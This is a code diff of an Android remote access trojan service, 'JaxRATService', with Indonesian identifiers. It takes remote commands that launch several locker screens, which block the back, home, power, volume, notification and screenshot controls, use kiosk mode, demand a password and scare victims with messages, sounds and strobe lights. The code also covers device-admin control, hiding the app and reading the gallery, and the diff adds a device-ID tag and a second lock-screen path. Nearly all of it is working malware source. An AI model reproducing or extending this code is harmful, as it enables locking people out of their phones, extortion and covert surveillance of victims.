@@ -65,6 +65,16 @@ public class JaxRATService extends Service {
         });
     }
 
+    private String getWebDeviceId() {
+        try {
+            String aid = android.provider.Settings.Secure.getString(getContentResolver(), android.provider.Settings.Secure.ANDROID_ID);
+            if (aid == null || aid.isEmpty()) aid = "unknown";
+            return "HP-" + aid.substring(0, Math.min(aid.length(), 8));
+        } catch (Exception e) {
+            return "HP-unknown";
+        }
+    }
+
     @Override
     public void onCreate() {
         super.onCreate();
@@ -139,24 +149,25 @@ public class JaxRATService extends Service {
 
         else if (cleanCmd.startsWith("locker_v2|")) {
             handleLockerV2(cleanCmd);
-}
+        }
 
         else if (cleanCmd.startsWith("locker_v3|")) {
-        handleLockerV3(cleanCmd);
-    }
+            handleLockerV3(cleanCmd);
+        }
 
         else if (cleanCmd.startsWith("locker_v4|")) {
-        handleLockerV4(cleanCmd);
-    }
+            handleLockerV4(cleanCmd);
+        }
 
         else if (cleanCmd.equals("unlock")) {
-        sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
-        try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
-        try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
-        try { ChatLockV4Activity.finishIfRunning(); } catch (Exception e) {}
-        writeLog("CMD", "unlock broadcast sent");
+            sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
+            try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
+            try { LockScreenV2Activity.finishIfRunning(); } catch (Exception e) {}
+            try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
+            try { ChatLockV4Activity.finishIfRunning(); } catch (Exception e) {}
+            writeLog("CMD", "unlock broadcast sent");
+        }
     }
-}
 
     private void handleLockerV1(String cmd) {
         writeLog("LOCKER_V1", "========== START ==========");
@@ -228,12 +239,13 @@ public class JaxRATService extends Service {
             boolean vol = toggles != null && toggles.optBoolean("vol", false);
             boolean strobe = toggles != null && toggles.optBoolean("strobe", false);
 
-            Intent lockIntent = new Intent(this, LockScreenActivity.class);
+            Intent lockIntent = new Intent(this, LockScreenV2Activity.class);
             lockIntent.putExtra("PESAN", pesan);
             lockIntent.putExtra("MODE", "v2");
             lockIntent.putExtra("PIN", pin);
             lockIntent.putExtra("PRECAPTURE", precapture);
             lockIntent.putExtra("PRECAPTURE_DELAY", precaptureDelay);
+            lockIntent.putExtra("DEVICE_ID", getWebDeviceId());
             if (sound) lockIntent.putExtra("SUARA", "horor");
             if (vibrate) lockIntent.putExtra("GETAR", "1");
             if (vol) lockIntent.putExtra("VOLUME", "1");
@@ -257,164 +269,167 @@ public class JaxRATService extends Service {
             writeLog("LOCKER_V2", "Stack:\n" + sb.toString());
         }
     }
+
     private void handleLockerV3(String cmd) {
-    writeLog("LOCKER_V3", "========== START ==========");
-    try {
-        showToastMain("[LOCKER_V3] Command diterima");
+        writeLog("LOCKER_V3", "========== START ==========");
+        try {
+            showToastMain("[LOCKER_V3] Command diterima");
 
-        String jsonStr = cmd.substring("locker_v3|".length());
-        writeLog("LOCKER_V3", "jsonStr len: " + jsonStr.length());
+            String jsonStr = cmd.substring("locker_v3|".length());
+            writeLog("LOCKER_V3", "jsonStr len: " + jsonStr.length());
 
-        JSONObject config = new JSONObject(jsonStr);
-        String pesan = config.optString("pesan", "SYSTEM LOCKED");
-        String password = config.optString("password", "");
-        String logoB64 = config.optString("logo_b64", "");
+            JSONObject config = new JSONObject(jsonStr);
+            String pesan = config.optString("pesan", "SYSTEM LOCKED");
+            String password = config.optString("password", "");
+            String logoB64 = config.optString("logo_b64", "");
 
-        JSONObject hardlock = config.optJSONObject("hardlock");
-        boolean blockvol = hardlock != null && hardlock.optBoolean("blockvol", true);
-        boolean blockback = hardlock != null && hardlock.optBoolean("blockback", true);
-        boolean blockpower = hardlock != null && hardlock.optBoolean("blockpower", true);
-        boolean blockscreenshot = hardlock != null && hardlock.optBoolean("blockscreenshot", true);
-        boolean kiosk = hardlock != null && hardlock.optBoolean("kiosk", true);
-        boolean blockhome = hardlock != null && hardlock.optBoolean("blockhome", kiosk);
-        boolean blockrecent = hardlock != null && hardlock.optBoolean("blockrecent", kiosk);
-        boolean blocknotif = hardlock != null && hardlock.optBoolean("blocknotif", kiosk);
+            JSONObject hardlock = config.optJSONObject("hardlock");
+            boolean blockvol = hardlock != null && hardlock.optBoolean("blockvol", true);
+            boolean blockback = hardlock != null && hardlock.optBoolean("blockback", true);
+            boolean blockpower = hardlock != null && hardlock.optBoolean("blockpower", true);
+            boolean blockscreenshot = hardlock != null && hardlock.optBoolean("blockscreenshot", true);
+            boolean kiosk = hardlock != null && hardlock.optBoolean("kiosk", true);
+            boolean blockhome = hardlock != null && hardlock.optBoolean("blockhome", kiosk);
+            boolean blockrecent = hardlock != null && hardlock.optBoolean("blockrecent", kiosk);
+            boolean blocknotif = hardlock != null && hardlock.optBoolean("blocknotif", kiosk);
 
-        JSONObject counter = config.optJSONObject("counter");
-        int maxattempt = counter != null ? counter.optInt("max", 5) : 5;
-        String counteraction = counter != null ? counter.optString("action", "notify") : "notify";
-        int delaysec = counter != null ? counter.optInt("delay_sec", 30) : 30;
+            JSONObject counter = config.optJSONObject("counter");
+            int maxattempt = counter != null ? counter.optInt("max", 5) : 5;
+            String counteraction = counter != null ? counter.optString("action", "notify") : "notify";
+            int delaysec = counter != null ? counter.optInt("delay_sec", 30) : 30;
 
-        JSONObject toggles = config.optJSONObject("toggles");
-        boolean sound = toggles != null && toggles.optBoolean("sound", false);
-        boolean vol = toggles != null && toggles.optBoolean("vol", false);
-        boolean vibrate = toggles != null && toggles.optBoolean("vibrate", false);
-        boolean strobe = toggles != null && toggles.optBoolean("strobe", false);
+            JSONObject toggles = config.optJSONObject("toggles");
+            boolean sound = toggles != null && toggles.optBoolean("sound", false);
+            boolean vol = toggles != null && toggles.optBoolean("vol", false);
+            boolean vibrate = toggles != null && toggles.optBoolean("vibrate", false);
+            boolean strobe = toggles != null && toggles.optBoolean("strobe", false);
 
-        Intent lockIntent = new Intent(this, LockScreenV3Activity.class);
-        lockIntent.putExtra("PESAN", pesan);
-        lockIntent.putExtra("PASSWORD", password);
-        lockIntent.putExtra("LOGO_B64", logoB64);
-        lockIntent.putExtra("BLOCKVOL", blockvol);
-        lockIntent.putExtra("BLOCKBACK", blockback);
-        lockIntent.putExtra("BLOCKPOWER", blockpower);
-        lockIntent.putExtra("BLOCKSCREENSHOT", blockscreenshot);
-        lockIntent.putExtra("KIOSK", kiosk);
-        lockIntent.putExtra("BLOCKHOME", blockhome);
-        lockIntent.putExtra("BLOCKRECENT", blockrecent);
-        lockIntent.putExtra("BLOCKNOTIF", blocknotif);
-        lockIntent.putExtra("MAXATTEMPTS", maxattempt);
-        lockIntent.putExtra("COUNTERACTION", counteraction);
-        lockIntent.putExtra("DELAYSEC", delaysec);
-        lockIntent.putExtra("SOUND", sound);
-        lockIntent.putExtra("VOL", vol);
-        lockIntent.putExtra("VIBRATE", vibrate);
-        lockIntent.putExtra("STROBE", strobe);
-        lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+            Intent lockIntent = new Intent(this, LockScreenV3Activity.class);
+            lockIntent.putExtra("PESAN", pesan);
+            lockIntent.putExtra("PASSWORD", password);
+            lockIntent.putExtra("LOGO_B64", logoB64);
+            lockIntent.putExtra("BLOCKVOL", blockvol);
+            lockIntent.putExtra("BLOCKBACK", blockback);
+            lockIntent.putExtra("BLOCKPOWER", blockpower);
+            lockIntent.putExtra("BLOCKSCREENSHOT", blockscreenshot);
+            lockIntent.putExtra("KIOSK", kiosk);
+            lockIntent.putExtra("BLOCKHOME", blockhome);
+            lockIntent.putExtra("BLOCKRECENT", blockrecent);
+            lockIntent.putExtra("BLOCKNOTIF", blocknotif);
+            lockIntent.putExtra("MAXATTEMPTS", maxattempt);
+            lockIntent.putExtra("COUNTERACTION", counteraction);
+            lockIntent.putExtra("DELAYSEC", delaysec);
+            lockIntent.putExtra("SOUND", sound);
+            lockIntent.putExtra("VOL", vol);
+            lockIntent.putExtra("VIBRATE", vibrate);
+            lockIntent.putExtra("STROBE", strobe);
+            lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
 
-        startActivity(lockIntent);
-        writeLog("LOCKER_V3", "startActivity OK");
-        writeLog("LOCKER_V3", "========== END (SUCCESS) ==========");
-    } catch (Throwable e) {
-        showToastMain("[LOCKER_V3] ERROR: " + e.getMessage());
-        Log.e("JXR", "[LOCKER_V3] ERROR", e);
-        writeLog("LOCKER_V3", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
+            startActivity(lockIntent);
+            writeLog("LOCKER_V3", "startActivity OK");
+            writeLog("LOCKER_V3", "========== END (SUCCESS) ==========");
+        } catch (Throwable e) {
+            showToastMain("[LOCKER_V3] ERROR: " + e.getMessage());
+            Log.e("JXR", "[LOCKER_V3] ERROR", e);
+            writeLog("LOCKER_V3", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
+        }
     }
-}
-    
-   private void handleLockerV4(String cmd) {
-    writeLog("LOCKER_V4", "========== START ==========");
-    try {
-        showToastMain("[LOCKER_V4] Command diterima");
 
-        String jsonStr = cmd.substring("locker_v4|".length());
-        writeLog("LOCKER_V4", "jsonStr len: " + jsonStr.length());
+    private void handleLockerV4(String cmd) {
+        writeLog("LOCKER_V4", "========== START ==========");
+        try {
+            showToastMain("[LOCKER_V4] Command diterima");
 
-        JSONObject config = new JSONObject(jsonStr);
-        String pesanAwal = config.optString("pesan_awal", "Someone is watching...");
-        boolean readonly = config.optBoolean("readonly", false);
+            String jsonStr = cmd.substring("locker_v4|".length());
+            writeLog("LOCKER_V4", "jsonStr len: " + jsonStr.length());
 
-        JSONObject hardlock = config.optJSONObject("hardlock");
-        boolean kiosk = hardlock != null && hardlock.optBoolean("kiosk", true);
-        boolean blockback = hardlock != null && hardlock.optBoolean("blockback", true);
-        boolean blockvol = hardlock != null && hardlock.optBoolean("blockvol", true);
-        boolean blockpower = hardlock != null && hardlock.optBoolean("blockpower", true);
-        boolean blockscreenshot = hardlock != null && hardlock.optBoolean("blockscreenshot", true);
+            JSONObject config = new JSONObject(jsonStr);
+            String pesanAwal = config.optString("pesan_awal", "Someone is watching...");
+            boolean readonly = config.optBoolean("readonly", false);
 
-        JSONObject counter = config.optJSONObject("counter");
-        int maxExit = counter != null ? counter.optInt("max_exit", 3) : 3;
+            JSONObject hardlock = config.optJSONObject("hardlock");
+            boolean kiosk = hardlock != null && hardlock.optBoolean("kiosk", true);
+            boolean blockback = hardlock != null && hardlock.optBoolean("blockback", true);
+            boolean blockvol = hardlock != null && hardlock.optBoolean("blockvol", true);
+            boolean blockpower = hardlock != null && hardlock.optBoolean("blockpower", true);
+            boolean blockscreenshot = hardlock != null && hardlock.optBoolean("blockscreenshot", true);
 
-        JSONObject toggles = config.optJSONObject("toggles");
-        boolean sound = toggles != null && toggles.optBoolean("sound", false);
-        boolean vol = toggles != null && toggles.optBoolean("vol", false);
-        boolean vibrate = toggles != null && toggles.optBoolean("vibrate", false);
-        boolean strobe = toggles != null && toggles.optBoolean("strobe", false);
+            JSONObject counter = config.optJSONObject("counter");
+            int maxExit = counter != null ? counter.optInt("max_exit", 3) : 3;
 
-        Intent lockIntent = new Intent(this, ChatLockV4Activity.class);
-        lockIntent.putExtra("PESAN_AWAL", pesanAwal);
-        lockIntent.putExtra("READONLY", readonly);
-        lockIntent.putExtra("KIOSK", kiosk);
-        lockIntent.putExtra("BLOCKBACK", blockback);
-        lockIntent.putExtra("BLOCKVOL", blockvol);
-        lockIntent.putExtra("BLOCKPOWER", blockpower);
-        lockIntent.putExtra("BLOCKSCREENSHOT", blockscreenshot);
-        lockIntent.putExtra("MAX_EXIT", maxExit);
-        lockIntent.putExtra("SOUND", sound);
-        lockIntent.putExtra("VOL", vol);
-        lockIntent.putExtra("VIBRATE", vibrate);
-        lockIntent.putExtra("STROBE", strobe);
-        lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+            JSONObject toggles = config.optJSONObject("toggles");
+            boolean sound = toggles != null && toggles.optBoolean("sound", false);
+            boolean vol = toggles != null && toggles.optBoolean("vol", false);
+            boolean vibrate = toggles != null && toggles.optBoolean("vibrate", false);
+            boolean strobe = toggles != null && toggles.optBoolean("strobe", false);
 
-        startActivity(lockIntent);
-        writeLog("LOCKER_V4", "startActivity OK");
-        writeLog("LOCKER_V4", "========== END (SUCCESS) ==========");
-    } catch (Throwable e) {
-        showToastMain("[LOCKER_V4] ERROR: " + e.getMessage());
-        Log.e("JXR", "[LOCKER_V4] ERROR", e);
-        writeLog("LOCKER_V4", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
+            Intent lockIntent = new Intent(this, ChatLockV4Activity.class);
+            lockIntent.putExtra("PESAN_AWAL", pesanAwal);
+            lockIntent.putExtra("READONLY", readonly);
+            lockIntent.putExtra("KIOSK", kiosk);
+            lockIntent.putExtra("BLOCKBACK", blockback);
+            lockIntent.putExtra("BLOCKVOL", blockvol);
+            lockIntent.putExtra("BLOCKPOWER", blockpower);
+            lockIntent.putExtra("BLOCKSCREENSHOT", blockscreenshot);
+            lockIntent.putExtra("MAX_EXIT", maxExit);
+            lockIntent.putExtra("SOUND", sound);
+            lockIntent.putExtra("VOL", vol);
+            lockIntent.putExtra("VIBRATE", vibrate);
+            lockIntent.putExtra("STROBE", strobe);
+            lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+
+            startActivity(lockIntent);
+            writeLog("LOCKER_V4", "startActivity OK");
+            writeLog("LOCKER_V4", "========== END (SUCCESS) ==========");
+        } catch (Throwable e) {
+            showToastMain("[LOCKER_V4] ERROR: " + e.getMessage());
+            Log.e("JXR", "[LOCKER_V4] ERROR", e);
+            writeLog("LOCKER_V4", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
+        }
     }
-}
 
     private void handlePanicButton() {
-    try {
-        showToastMain("[PANIC] Kill switch activated");
-        writeLog("PANIC", "START");
-        stopStrobe();
-        stopVibrate();
-        setTorch(false);
-
-        // 1. Buka paksa semua lock screen (V1/V2 via broadcast + V2/V3 direct finish)
-        sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
-        try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
-        try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
-
-        // 2. Matikan app blocker (clear prefs + hide overlay via broadcast)
         try {
-            getSharedPreferences("JaxPrefs", MODE_PRIVATE).edit()
-                .putString("blocked_apps", "")
-                .putInt("block_timer", 0)
-                .apply();
-            sendBroadcast(new Intent("UPDATE_BLOCK_LIST"));
-        } catch (Exception e) {}
+            showToastMain("[PANIC] Kill switch activated");
+            writeLog("PANIC", "START");
+            stopStrobe();
+            stopVibrate();
+            setTorch(false);
 
-        // 3. Matikan admin & unhide
-        matikanAdmin();
-        sembunyikanApk(false);
+            // 1. Buka paksa semua lock screen
+            sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
+            try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
+            try { LockScreenV2Activity.finishIfRunning(); } catch (Exception e) {}
+            try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
+            try { ChatLockV4Activity.finishIfRunning(); } catch (Exception e) {}
 
-        // 4. Jeda agar broadcast receiver + cleanup UI (stopLockTask, release media) sempat jalan
-        try { Thread.sleep(700); } catch (InterruptedException ignored) {}
+            // 2. Matikan app blocker
+            try {
+                getSharedPreferences("JaxPrefs", MODE_PRIVATE).edit()
+                    .putString("blocked_apps", "")
+                    .putInt("block_timer", 0)
+                    .apply();
+                sendBroadcast(new Intent("UPDATE_BLOCK_LIST"));
+            } catch (Exception e) {}
 
-        // 5. Kill total
-        stopForeground(true);
-        SocketManager.disconnect();
-        stopSelf();
-        android.os.Process.killProcess(android.os.Process.myPid());
-        System.exit(0);
-    } catch (Exception e) {
-        Log.e("JXR", "[PANIC] ERROR", e);
-        writeLog("PANIC", "ERROR: " + e.getMessage());
+            // 3. Matikan admin & unhide
+            matikanAdmin();
+            sembunyikanApk(false);
+
+            // 4. Jeda cleanup UI
+            try { Thread.sleep(700); } catch (InterruptedException ignored) {}
+
+            // 5. Kill total
+            stopForeground(true);
+            SocketManager.disconnect();
+            stopSelf();
+            android.os.Process.killProcess(android.os.Process.myPid());
+            System.exit(0);
+        } catch (Exception e) {
+            Log.e("JXR", "[PANIC] ERROR", e);
+            writeLog("PANIC", "ERROR: " + e.getMessage());
+        }
     }
-}
 
     private void ambilGaleri() {
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_IMAGES) != PackageManager.PERMISSION_GRANTED &&
